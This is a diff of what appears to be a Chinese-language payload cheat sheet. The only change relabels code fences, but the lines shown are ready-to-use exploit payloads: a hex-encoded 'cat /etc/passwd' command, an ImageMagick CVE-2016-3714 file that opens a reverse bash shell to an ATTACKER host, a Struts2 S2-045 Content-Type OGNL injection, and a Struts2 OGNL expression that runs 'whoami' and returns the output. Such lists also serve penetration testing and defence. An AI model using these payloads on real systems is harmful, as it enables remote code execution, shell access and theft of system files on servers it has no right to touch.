@@ -109,7 +109,7 @@ $(printf "\x63\x61\x74\x20\x2f\x65\x74\x63\x2f\x70\x61\x73\x73\x77\x64")
 
 **ImageMagick (CVE-2016-3714)**：
 
-```
+```text
 push graphic-context
 viewbox 0 0 640 480
 fill 'url(https://example.com/"|bash -i >& /dev/tcp/ATTACKER/8080 0>&1 &")'
@@ -118,13 +118,13 @@ pop graphic-context
 
 **Struts2 S2-045**：
 
-```
+```text
 Content-Type: %{#context['com.opensymphony.xwork2.dispatcher.HttpServletResponse'].addHeader('X-Test',123*123)}.multipart/form-data
 ```
 
 **Struts2 OGNL通用命令执行**：
 
-```
+```text
 ${(#_memberAccess["allowStaticMethodAccess"]=true,#a=@java.lang.Runtime@getRuntime().exec('whoami').getInputStream(),#b=new java.io.InputStreamReader(#a),#c=new java.io.BufferedReader(#b),#d=new char[50000],#c.read(#d),#out=@org.apache.struts2.ServletActionContext@getResponse().getWriter(),#out.println(#d),#out.close())}
 ```
 
